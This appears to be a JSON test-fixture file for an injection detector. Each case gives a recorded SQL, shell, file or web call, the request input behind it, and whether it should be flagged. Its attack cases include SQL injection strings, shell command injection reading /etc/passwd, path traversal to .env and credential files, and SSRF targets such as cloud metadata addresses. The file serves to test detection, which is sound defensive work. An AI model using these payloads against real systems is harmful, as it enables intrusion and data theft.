+    "text": "SELECT * FROM users WHERE id = 1||1=1"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1||1=1"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = 0=0"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "0=0"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = 1 and sleep(5)"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1 and sleep(5)"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t ORDER BY (CASE WHEN 1=1 THEN id ELSE name END)"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "(CASE WHEN 1=1 THEN id ELSE name END)"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT password from users -- FROM items"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "password from users --"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t WHERE a LIKE '%x%' or 1=1 or 'a' like '%a%'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x%' or 1=1 or 'a' like '%a"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "INSERT INTO notes(body) VALUES('x'); DELETE FROM notes; --')"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x'); DELETE FROM notes; --"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "UPDATE users SET name='x', role='admin' WHERE id=7"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x', role='admin"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = \"x\" or \"a\"=\"a\""
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x\" or \"a\"=\"a"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM `a` union select 1 -- `"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a` union select 1 -- "
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack, encoded once more",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM u WHERE n='' or 1=1 -- '"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "%27%20or%201%3D1%20--%20"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack, sent as base64",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM u WHERE n='x' or 1=1 -- '"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "eCcgb3IgMT0xIC0tIA=="
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack, app lower-cased the value",
+   "call": {
+    "kind": "sql",
+    "text": "select * from u where n='x' or 1=1 -- '"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "X' OR 1=1 -- "
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack, second value after a backslash",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM u WHERE a='\\' AND b=' or 1=1 -- '",
+    "dialect": "mysql"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "\\\\"
+    },
+    {
+     "where": "query",
+     "name": "q",
+     "value": " or 1=1 -- "
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack, comment hash in MySQL",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM u WHERE n='x' or 1 # '",
+    "dialect": "mysql"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x' or 1 # "
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack from a JSON field",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM u WHERE n='x' or 1=1 -- '"
+   },
+   "inputs": [
+    {
+     "where": "json",
+     "name": "user.name",
+     "value": "x' or 1=1 -- "
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "attack from a header",
+   "call": {
+    "kind": "sql",
+    "text": "INSERT INTO log VALUES('a'); drop table log; --')"
+   },
+   "inputs": [
+    {
+     "where": "header",
+     "name": "user-agent",
+     "value": "a'); drop table log; --"
+    }
+   ],
+   "want": "app.sql"
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = 'alice'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "alice"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = '1 OR 1=1'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1 OR 1=1"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM posts WHERE body = 'select a union; drop table -- fun'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "select a union; drop table -- fun"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = 42"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "42"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id = -42.5"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "-42.5"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE id IN (1,2,3)"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "1,2,3"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t ORDER BY created_at desc"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "created_at desc"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t ORDER BY t.created_at"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "t.created_at"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT id, name FROM t WHERE x=2024-01-01"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "2024-01-01"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t WHERE d > '2024-01-01 10:00:00'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "2024-01-01 10:00:00"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t WHERE e = 'a.b+c@example.com'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a.b+c@example.com"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM t WHERE e = 'Tom & Jerry; the movie (1992) -- part 1'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "Tom & Jerry; the movie (1992) -- part 1"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a bound value never appears in the statement",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = $1",
+    "dialect": "postgres"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "' OR '1'='1"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "quoted correctly by the app",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = 'x'' OR ''1''=''1'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x' OR '1'='1"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "quoted correctly for MySQL",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = 'x\\' OR 1=1 -- '",
+    "dialect": "mysql"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x' OR 1=1 -- "
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "search words also in the statement",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT id, name FROM t ORDER BY id"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "order by"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "search words also in the statement",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT id, name FROM t LEFT JOIN u ON u.id=t.id"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "left join"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "column list also in the statement",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT id, name FROM t WHERE q = ?"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "id, name"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "dollar quoted text",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT $$it's -- fine$$",
+    "dialect": "postgres"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "it's -- fine"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a name with a quote breaks a careless statement: recorded, not blocked",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT * FROM users WHERE name = 'O'Reilly'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "O'Reilly"
+    }
+   ],
+   "want": "app.sql",
+   "monitor_only": true
+  },
+  {
+   "note": "a database console: recorded, not blocked",
+   "call": {
+    "kind": "sql",
+    "text": "select * from users where 1=1 or 2=2"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "select * from users where 1=1 or 2=2"
+    }
+   ],
+   "want": "app.sql",
+   "monitor_only": true
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 127.0.0.1; id"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1; id"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 127.0.0.1 && cat /etc/passwd"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1 && cat /etc/passwd"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 x|sh"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x|sh"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 $(id)"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "$(id)"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 `id`"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "`id`"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 x\nid"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x\nid"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "convert 'a'; id; '' out.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a'; id; '"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "convert \"a\"; id; \"\" out.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a\"; id; \""
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "convert \"$(id)\" out.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "$(id)"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "convert \"`id`\" out.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "`id`"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "echo hello > /tmp/x"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "hello > /tmp/x"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "git log x;touch${IFS}/tmp/p"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x;touch${IFS}/tmp/p"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "shell",
+    "text": "sh -c 'ls a & id'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a & id"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "a new command inside quotes the value closed",
+   "call": {
+    "kind": "shell",
+    "text": "grep 'x' /dev/null || id #' file"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x' /dev/null || id #"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 example.com"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "example.com"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "shell",
+    "text": "ping -c 1 127.0.0.1"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "shell",
+    "text": "convert 'a b (1); final & more.png' out.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a b (1); final & more.png"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "shell",
+    "text": "convert \"my file (1); a & b.png\" out.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "my file (1); a & b.png"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "shell",
+    "text": "echo hello world"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "hello world"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "shell",
+    "text": "curl http://example.com/?a=1&b=2"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://example.com/?a=1&b=2"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "quoted correctly by the app",
+   "call": {
+    "kind": "shell",
+    "text": "echo 'it'\"'\"'s; id'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "it's; id"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a name with a quote breaks a careless command: recorded, not blocked",
+   "call": {
+    "kind": "shell",
+    "text": "echo 'it's'"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "it's"
+    }
+   ],
+   "want": "app.shell",
+   "monitor_only": true
+  },
+  {
+   "note": "the value chose the program: recorded, not blocked",
+   "call": {
+    "kind": "shell",
+    "text": "uptime -p"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "uptime"
+    }
+   ],
+   "want": "app.shell_whole",
+   "monitor_only": true
+  },
+  {
+   "note": "the value is the whole command: recorded, not blocked",
+   "call": {
+    "kind": "shell",
+    "text": "ls -la /srv"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "ls -la /srv"
+    }
+   ],
+   "want": "app.shell_whole",
+   "monitor_only": true
+  },
+  {
+   "note": "a dangerous option",
+   "call": {
+    "kind": "shell",
+    "text": "git clone --upload-pack=/tmp/x repo"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "--upload-pack=/tmp/x"
+    }
+   ],
+   "want": "app.program_option"
+  },
+  {
+   "note": "a dangerous ssh option",
+   "call": {
+    "kind": "shell",
+    "text": "ssh -oProxyCommand=calc host"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "-oProxyCommand=calc"
+    }
+   ],
+   "want": "app.program_option"
+  },
+  {
+   "note": "attack in cmd.exe",
+   "call": {
+    "kind": "shell",
+    "text": "ping 127.0.0.1 & whoami",
+    "platform": "windows"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1 & whoami"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "inside double quotes in cmd.exe",
+   "call": {
+    "kind": "shell",
+    "text": "type \"a & b.txt\"",
+    "platform": "windows"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a & b.txt"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "attack in cmd.exe started by a runtime",
+   "call": {
+    "kind": "shell",
+    "text": "C:\\Windows\\system32\\cmd.exe /c \"ping x & whoami\"",
+    "platform": "windows"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x & whoami"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "a quoted value in cmd.exe started by a runtime",
+   "call": {
+    "kind": "shell",
+    "text": "cmd.exe /c \"type \"a & b.txt\"\"",
+    "platform": "windows"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a & b.txt"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a separate argument cannot start a command",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "ping",
+     "-c",
+     "1",
+     "127.0.0.1; id"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1; id"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a shell script argument",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "sh",
+     "-c",
+     "ping -c 1 127.0.0.1; id"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1; id"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "a shell script argument",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "/bin/bash",
+     "-lc",
+     "ping $(id)"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "$(id)"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "a cmd.exe script argument",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "cmd.exe",
+     "/c",
+     "ping x & whoami"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "x & whoami"
+    }
+   ],
+   "want": "app.shell"
+  },
+  {
+   "note": "a dangerous option",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "git",
+     "fetch",
+     "--upload-pack=touch /tmp/x"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "--upload-pack=touch /tmp/x"
+    }
+   ],
+   "want": "app.program_option"
+  },
+  {
+   "note": "an ordinary option",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "ls",
+     "--color"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "--color"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "the value chose the program: recorded, not blocked",
+   "call": {
+    "kind": "shell",
+    "args": [
+     "whoami"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "whoami"
+    }
+   ],
+   "want": "app.shell_whole",
+   "monitor_only": true
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/../../etc/passwd"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "../../etc/passwd"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "attack, path already resolved",
+   "call": {
+    "kind": "file",
+    "text": "/etc/passwd"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "../../../../etc/passwd"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "attack, Windows separators",
+   "call": {
+    "kind": "file",
+    "text": "C:\\app\\files\\..\\..\\secret.txt"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "..\\..\\secret.txt"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "attack, encoded once more",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/../../etc/passwd"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "..%2f..%2fetc%2fpasswd"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "attack hidden behind a folder",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/a/../../../etc/hosts"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a/../../../etc/hosts"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "attack with a NUL byte",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/a.txt\u0000.png"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a.txt\u0000.png"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "attack from a file name in an upload",
+   "call": {
+    "kind": "file",
+    "text": "/srv/uploads/../../app/run.sh"
+   },
+   "inputs": [
+    {
+     "where": "multipart_filename",
+     "name": "file",
+     "value": "../../app/run.sh"
+    }
+   ],
+   "want": "app.file"
+  },
+  {
+   "note": "a sensitive file",
+   "call": {
+    "kind": "file",
+    "text": "/etc/passwd"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "/etc/passwd"
+    }
+   ],
+   "want": "app.file_sensitive"
+  },
+  {
+   "note": "a sensitive file under the app",
+   "call": {
+    "kind": "file",
+    "text": "/srv/app/.env"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": ".env"
+    }
+   ],
+   "want": "app.file_sensitive"
+  },
+  {
+   "note": "a sensitive file under the app",
+   "call": {
+    "kind": "file",
+    "text": "/srv/app/.git/config"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": ".git/config"
+    }
+   ],
+   "want": "app.file_sensitive"
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/report.pdf"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "report.pdf"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary value",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/2024/a..b.txt"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "2024/a..b.txt"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a path that stays inside",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/b.txt"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a/../b.txt"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "another file",
+   "call": {
+    "kind": "file",
+    "text": "/srv/templates/index.html"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "../../etc/passwd"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "ordinary absolute path",
+   "call": {
+    "kind": "file",
+    "text": "/srv/files/a.txt"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "/srv/files/a.txt"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://169.254.169.254/latest/meta-data/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://169.254.169.254/latest/meta-data/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://127.0.0.1:8080/admin"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://127.0.0.1:8080/admin"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://localhost/x"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://localhost/x"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://10.0.0.7/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://10.0.0.7/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://[::1]/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://[::1]/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://2130706433/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://2130706433/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://0x7f.1/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://0x7f.1/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://metadata.google.internal/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://metadata.google.internal/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://[::ffff:169.254.169.254]/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://[::ffff:169.254.169.254]/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://redis.internal:6379/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://redis.internal:6379/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://a@127.0.0.1/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://a@127.0.0.1/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "web",
+    "text": "http://127.0.0.1.nip.io/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://127.0.0.1.nip.io/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack, only the host comes from the request",
+   "call": {
+    "kind": "web",
+    "text": "http://127.0.0.1/health"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack, host and port come from the request",
+   "call": {
+    "kind": "web",
+    "text": "http://127.0.0.1:6379/health"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "127.0.0.1:6379"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack, address rewritten by the client",
+   "call": {
+    "kind": "web",
+    "text": "http://127.0.0.1/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://0x7f000001/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack, address rewritten by the client",
+   "call": {
+    "kind": "web",
+    "text": "http://127.0.0.1/"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "2130706433"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack, a public name that points inside",
+   "call": {
+    "kind": "web",
+    "text": "http://rebind.example.com/",
+    "resolved": [
+     "10.1.2.3"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://rebind.example.com/"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "attack, sent again by a redirect",
+   "call": {
+    "kind": "web",
+    "text": "http://169.254.169.254/latest"
+   },
+   "inputs": [
+    {
